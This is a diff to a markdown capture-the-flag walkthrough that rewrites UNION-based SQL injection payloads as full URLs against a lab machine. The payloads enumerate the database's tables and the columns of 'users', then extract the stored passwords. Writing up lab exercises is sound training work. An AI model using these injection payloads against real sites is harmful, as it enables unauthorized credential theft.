@@ -48,17 +48,16 @@ So we know that we are dealing with some kind of database and a few characters t
 ![Screenshot from 2023-08-12 17-27-35](https://github.com/CTF-Walkthroughs/CTF-Walkthroughs-Wiki/assets/97861439/b5a0fb16-0b30-4a2a-beb7-a4be73449a96)
 
 Further enumeration led me to expose the table names:
-?id=1 union select 1,2,3 ,group_concat(table_name),5 from information_schema.tables where table_schema = database()
+`http://10.10.169.116/item.php?id=1 union select 1,2,3 ,group_concat(table_name),5 from information_schema.tables where table_schema = database()`
 
 And the columns of table 'users':
 
-?id=1 union select 1,2,3, group_concat(column_name),5 from information
+`http://10.10.169.116/item.php?id=1 union select 1,2,3, group_concat(column_name),5 from information_schema.columns where table_schema = database() and table_name = “users”
 
 ![image](https://github.com/CTF-Walkthroughs/CTF-Walkthroughs-Wiki/assets/97861439/f464dd40-e1db-49b0-a112-995de458d92d)
 
-
 And finally we can grab the password:
-?id=5 union select 1,2,3,password,5 from users
+`http://10.10.169.116/item.php?id=5 union select 1,2,3,password,5 from users`
 
 ![image](https://github.com/CTF-Walkthroughs/CTF-Walkthroughs-Wiki/assets/97861439/f464dd40-e1db-49b0-a112-995de458d92d)
 
